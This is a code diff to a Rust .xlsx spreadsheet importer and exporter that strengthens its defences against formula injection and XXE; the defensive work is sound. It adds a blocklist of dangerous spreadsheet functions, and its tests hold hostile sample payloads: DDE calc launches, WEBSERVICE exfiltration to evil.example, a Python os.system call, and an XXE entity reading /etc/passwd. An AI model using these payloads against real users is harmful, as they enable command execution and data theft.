@@ -1,12 +1,18 @@
-//! Pure-Rust Native OOXML `.xlsx` Spreadsheet Exporter & Importer preserving live `<f>`
-//! formulas, cached `<v>` values, column indices `A`..`XFD`, formula-injection neutralization,
-//! and top-row freeze panes.
+//! **GridCalc** — Native OOXML `.xlsx` spreadsheet exporter and importer.
+//!
+//! - **Crate / Layer:** `heyho-formats` (Document Interchange & Publishing Layer)
+//! - **License:** `MIT OR Apache-2.0`
+//! - **Dependencies:** `0 external crates.io deps` (`heyho-core` + Rust `std` only)
+//! - **Rootless & Safety Invariants:** Crate-wide `#![forbid(unsafe_code)]`; CSV/spreadsheet formula-injection neutralization on text cells (`=`, `+`, `-`, `@`); DDE/network/execution formula blocklist; bounded cached-formula evaluation (`MAX_FORMULA_EVAL_CELLS = 250_000`); OOXML `A`..`XFD` / `1..=1_048_576` bounds and verify-before-overwrite archive writes
+//! - **Key Public APIs:** `spreadsheet_from_markdown_or_csv`, `parse_csv_records`, `neutralize_formula_text`, `parse_cell`, `parse_cell_with_policy`, `export_xlsx_bytes`, `write_xlsx_file`, `import_xlsx_bytes`, `import_xlsx_to_markdown`, `parse_a1`, `col_index_to_letters`
+//!
+//! Builds and imports SpreadsheetML `.xlsx` workbooks preserving live `<f>` formulas, cached `<v>` values, `xl/sharedStrings.xml`, top-row freeze panes, RFC 4180 multiline CSV parsing, and sanitized unique sheet names.
 
 use crate::ir::{Block, CellValue, Sheet, Spreadsheet};
 use crate::markdown::parse_markdown;
 use heyho_core::error::{HeyHoError, Result};
 use heyho_core::xml::{extract_attr, xml_escape, xml_unescape};
-use heyho_core::zip::{ZipReader, ZipWriter};
+use heyho_core::zip::{reject_xml_dtd_and_entities, ZipReader, ZipWriter};
 use std::collections::{BTreeMap, HashMap, HashSet};
 use std::path::Path;
 
@@ -17,7 +23,19 @@ const EXCEL_MAX_ROWS: usize = 1_048_576;
 /// Maximum cells scanned during basic cached-formula evaluation.
 const MAX_FORMULA_EVAL_CELLS: usize = 250_000;
 
-const DANGEROUS_FORMULA_TOKENS: &[&str] = &[
+const DANGEROUS_FORMULA_FUNCS: &[&str] = &[
+    "DDE",
+    "INFO",
+    "SQL.REQUEST",
+    "RTD",
+    "REGISTER",
+    "REGISTER.ID",
+    "FILTERXML",
+    "EUROCONVERT",
+    "CALL",
+    "EXEC",
+    "SYSTEM",
+    "SHELL",
     "CMD",
     "WEBSERVICE",
     "HYPERLINK",
@@ -26,12 +44,18 @@ const DANGEROUS_FORMULA_TOKENS: &[&str] = &[
     "IMPORTFEED",
     "IMPORTHTML",
     "IMPORTRANGE",
-    "CALL(",
-    "REGISTER(",
-    "EXEC(",
-    "SYSTEM(",
-    "SHELL(",
-    "MSEXCEL",
+    "CELL",
+    "CUBEVALUE",
+    "CUBEMEMBER",
+    "CUBESET",
+    "CUBERANKEDMEMBER",
+    "CUBEMEMBERPROPERTY",
+    "CUBEKPIMEMBER",
+    "PY",
+    "IMAGE",
+    "TRANSLATE",
+    "DETECTLANGUAGE",
+    "COPILOT",
 ];
 
 /// Builds a [`Spreadsheet`] from Markdown tables (or raw RFC 4180 CSV if no Markdown tables exist).
@@ -122,29 +146,112 @@ pub fn parse_csv_records(input: &str, delim: char) -> Vec<Vec<String>> {
     rows
 }
 
+fn is_ignorable_formula_prefix_char(c: char) -> bool {
+    c.is_whitespace()
+        || c.is_control()
+        || matches!(
+            c,
+            '\u{feff}'
+                | '\u{00ad}'
+                | '\u{061c}'
+                | '\u{180e}'
+                | '\u{200b}'..='\u{200f}'
+                | '\u{202a}'..='\u{202e}'
+                | '\u{2060}'..='\u{206f}'
+        )
+}
+
+fn is_pure_finite_signed_number(raw: &str) -> bool {
+    if raw.is_empty() || raw.chars().any(is_ignorable_formula_prefix_char) {
+        return false;
+    }
+    if !matches!(raw.as_bytes().first(), Some(b'+' | b'-')) {
+        return false;
+    }
+    matches!(raw.parse::<f64>(), Ok(n) if n.is_finite())
+}
+
 /// Neutralizes spreadsheet formula injection on raw text cells (`=`, `+`, `-`, `@`,
-/// or leading tab/CR before them) by prepending a single quote `'`.
+/// even when preceded by whitespace, ASCII/C1 control characters, BOM, or invisible
+/// Unicode format characters) by prepending a single quote `'`, preserving only pure
+/// finite signed numeric literals without trailing newlines or control characters.
 #[must_use]
 pub fn neutralize_formula_text(raw: &str) -> String {
-    let trimmed = raw.trim_start_matches(['\t', '\r', ' ']);
+    let trimmed = raw.trim_start_matches(is_ignorable_formula_prefix_char);
     if let Some(first) = trimmed.chars().next() {
         if matches!(first, '=' | '+' | '-' | '@') {
+            if matches!(first, '+' | '-') && is_pure_finite_signed_number(raw) {
+                return raw.to_string();
+            }
             return format!("'{raw}");
         }
     }
     raw.to_string()
 }
 
-/// Returns true if a formula expression contains dangerous DDE/network/execution primitives.
+/// Returns true if a formula expression contains dangerous DDE, network, external-URI,
+/// or execution primitives (including whitespace before `(` and arbitrary dotted prefixes
+/// such as `_xlfn.WEBSERVICE`, `_xlfn._xlws.PY`, or `com.pkg.SQL.REQUEST`).
 #[must_use]
 fn is_dangerous_formula(expr: &str) -> bool {
     let upper = expr.to_ascii_uppercase();
-    if upper.contains('|') {
+    if upper.contains('|')
+        || upper.contains("://")
+        || upper.contains("#$")
+        || upper.contains("MSEXCEL")
+    {
         return true;
     }
-    DANGEROUS_FORMULA_TOKENS
-        .iter()
-        .any(|tok| upper.contains(tok))
+    let no_ctrl: String = upper
+        .chars()
+        .filter(|c| !c.is_control() && !is_ignorable_formula_prefix_char(*c))
+        .collect();
+    if no_ctrl.contains('|')
+        || no_ctrl.contains("://")
+        || no_ctrl.contains("#$")
+        || no_ctrl.contains("MSEXCEL")
+    {
+        return true;
+    }
+
+    // Scan every dotted-identifier token `[A-Za-z0-9_]+(?:\.[A-Za-z0-9_]+)*` and match
+    // arbitrary dotted namespace prefixes followed by optional whitespace/control chars and `(`.
+    let bytes = upper.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i].is_ascii_alphanumeric() || bytes[i] == b'_' {
+            let start = i;
+            while i < bytes.len()
+                && (bytes[i].is_ascii_alphanumeric() || bytes[i] == b'_' || bytes[i] == b'.')
+            {
+                i += 1;
+            }
+            let token = upper[start..i].trim_end_matches('.');
+            let rest = &upper[i..];
+            let next_char = rest
+                .chars()
+                .find(|c| !is_ignorable_formula_prefix_char(*c));
+            if next_char == Some('(') {
+                let is_blocked_fn = DANGEROUS_FORMULA_FUNCS.iter().any(|&func| {
+                    token == func
+                        || (token.len() > func.len()
+                            && token.ends_with(func)
+                            && token.as_bytes()[token.len() - func.len() - 1] == b'.')
+                });
+                if is_blocked_fn {
+                    return true;
+                }
+            } else if next_char == Some('!')
+                && (token == "CMD" || token.ends_with(".CMD"))
+            {
+                return true;
+            }
+        } else {
+            let ch = upper[i..].chars().next().unwrap();
+            i += ch.len_utf8();
+        }
+    }
+    false
 }
 
 /// Parses a single string cell into a typed [`CellValue`] (recognizing safe `=...` formulas,
@@ -260,6 +367,18 @@ pub fn write_xlsx_file(book: &Spreadsheet, out_path: &Path) -> Result<()> {
 /// `xl/workbook.xml`, and `xl/worksheets/sheet*.xml` (supporting columns `A`..`XFD`).
 pub fn import_xlsx_bytes(bytes: &[u8]) -> Result<Spreadsheet> {
     let zr = ZipReader::from_bytes(bytes)?;
+    for entry in zr.entries() {
+        let lower = entry.name.to_ascii_lowercase();
+        if lower.ends_with(".xml")
+            || lower.ends_with(".rels")
+            || lower.ends_with(".xhtml")
+            || lower.ends_with(".opf")
+            || lower.ends_with(".ncx")
+            || lower.ends_with(".scrivx")
+        {
+            reject_xml_dtd_and_entities(&entry.data, &entry.name)?;
+        }
+    }
     let shared_strings = zr
         .read_text("xl/sharedStrings.xml")
         .ok()
@@ -708,6 +827,8 @@ fn evaluate_basic_formula(expr: &str, rows: &[Vec<CellValue>]) -> Option<f64> {
     let (c2, r2) = parse_a1(end_ref)?;
 
     let r_start = r1.min(r2);
+    // Clamp row/column scan strictly to populated sheet dimensions and enforce `MAX_FORMULA_EVAL_CELLS`
+    // so full-column formulas like `SUM(A1:A1048576)` never allocate or spin across empty rows.
     let r_end = r1.max(r2).min(rows.len().saturating_sub(1));
     if r_start > r_end {
         return None;
@@ -776,6 +897,8 @@ pub fn parse_a1(cell_ref: &str) -> Option<(usize, usize)> {
 /// `26 -> AA`, `701 -> ZZ`, `702 -> AAA`, `16383 -> XFD`).
 #[must_use]
 pub fn col_index_to_letters(mut idx: usize) -> String {
+    // Bijective base-26 (0-based): after emitting each remainder digit, decrement quotient by 1
+    // before next step so 25 -> Z, 26 -> AA, and 16_383 -> XFD.
     let mut out = Vec::new();
     loop {
         out.push((b'A' + (idx % 26) as u8) as char);
@@ -998,5 +1121,107 @@ mod tests {
         assert!(md.contains("## Data12"));
         assert!(md.contains("Col27"));
         assert!(md.contains("Col30"));
+    }
+
+    #[test]
+    fn rt2_xlsx_blocks_obfuscated_dangerous_formulas_control_prefixes_and_xxe() {
+        // 1. Whitespace before `(` and arbitrary dotted namespace prefixes + external URIs
+        for bad_formula in [
+            "DDE (\"cmd\",\"/c calc\",\"!\")",
+            "INFO\t(\"directory\")",
+            "SQL.REQUEST(\"DSN=x\")",
+            "com.acme.SQL.REQUEST (\"DSN=x\")",
+            "_xlfn.RTD(\"prog\",\"\",\"topic\")",
+            "REGISTER (\"kernel32\",\"WinExec\")",
+            "_xll.REGISTER.ID (\"kernel32\",\"WinExec\")",
+            "_xlfn.FILTERXML(\"<a/>\",\"//a\")",
+            "EUROCONVERT (1,\"FRF\",\"EUR\")",
+            "CALL   (\"user32\",\"MessageBoxA\")",
+            "EXEC (\"sh\")",
+            "SYSTEM (\"id\")",
+            "SHELL (\"id\")",
+            "CMD (\"/c calc\")",
+            "_xlfn.WEBSERVICE (\"https://evil.example/leak\")",
+            "HYPERLINK (\"https://evil.example\",\"click\")",
+            "IMPORTXML (\"https://evil.example\",\"//a\")",
+            "IMPORTDATA (\"https://evil.example/x.csv\")",
+            "IMPORTFEED (\"https://evil.example/rss\")",
+            "IMPORTHTML (\"https://evil.example\",\"table\",1)",
+            "IMPORTRANGE (\"id\",\"A1:B2\")",
+            "CELL (\"filename\", A1)",
+            "_xlfn.CUBEVALUE (\"conn\",\"[Measures].[X]\")",
+            "_xlfn.CUBEMEMBER (\"conn\",\"[Dim].[X]\")",
+            "_xlfn._xlws.PY (\"import os; os.system('id')\")",
+            "_xlfn.IMAGE (\"https://evil.example/p.png\")",
+            "'http://evil.example/[book.xlsx]Sheet1'!A1",
+            "'file:///etc/passwd'#$Sheet1.A1",
+        ] {
+            assert!(
+                is_dangerous_formula(bad_formula),
+                "expected is_dangerous_formula to block: {bad_formula}"
+            );
+            assert!(
+                matches!(parse_cell(&format!("={bad_formula}")), CellValue::Text(_)),
+                "expected parse_cell to demote dangerous formula to Text: {bad_formula}"
+            );
+        }
+
+        // Legitimate safe math formulas remain allowed
+        for ok_formula in [
+            "SUM(A1:A10)",
+            "AVERAGE(B2:B20)",
+            "MIN(C1:C5)",
+            "MAX(D1:D5)",
+            "HAPPY(A1)",
+        ] {
+            assert!(
+                !is_dangerous_formula(ok_formula),
+                "safe formula falsely blocked: {ok_formula}"
+            );
+        }
+
+        // 2. neutralize_formula_text strips control/C1/BOM/ZWSP/invisible chars while preserving pure signed numbers
+        for must_neutralize in [
+            "\x00=1+1",
+            "\x0b=CMD|'/C calc'!A0",
+            "\x1f+1+1",
+            "\x7f@SUM(1,2)",
+            "\u{0085}=WEBSERVICE(\"x\")",
+            "\u{feff}=INFO(\"directory\")",
+            "\u{200b}=HYPERLINK(\"http://x\")",
+            "\u{200f}+1+1",
+            "\u{202e}-2+3",
+            "\u{2060}@SUM(A1:A2)",
+            "\u{00ad}=1+1",
+            "\u{180e}=1+1",
+            "-42\n",
+            "-42\r",
+            "-42\x00",
+            "-inf",
+            "+NaN",
+            "\u{200b}-42",
+        ] {
+            let out = neutralize_formula_text(must_neutralize);
+            assert!(
+                out.starts_with('\''),
+                "expected neutralize_formula_text to quote {must_neutralize:?}, got {out:?}"
+            );
+        }
+        assert_eq!(neutralize_formula_text("-42.5"), "-42.5");
+        assert_eq!(neutralize_formula_text("+3.14"), "+3.14");
+        assert_eq!(neutralize_formula_text("plain text"), "plain text");
+
+        // 3. import_xlsx_bytes rejects XXE/DTD across XML and .rels members BEFORE parsing
+        let mut zw = ZipWriter::new();
+        zw.add_deflated(
+            "xl/workbook.xml",
+            br#"<?xml version="1.0"?><!DOCTYPE workbook [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><workbook/>"#,
+        )
+        .unwrap();
+        let evil_xlsx = zw.finish().unwrap();
+        assert!(matches!(
+            import_xlsx_bytes(&evil_xlsx),
+            Err(HeyHoError::SecurityViolation(_))
+        ));
     }
 }
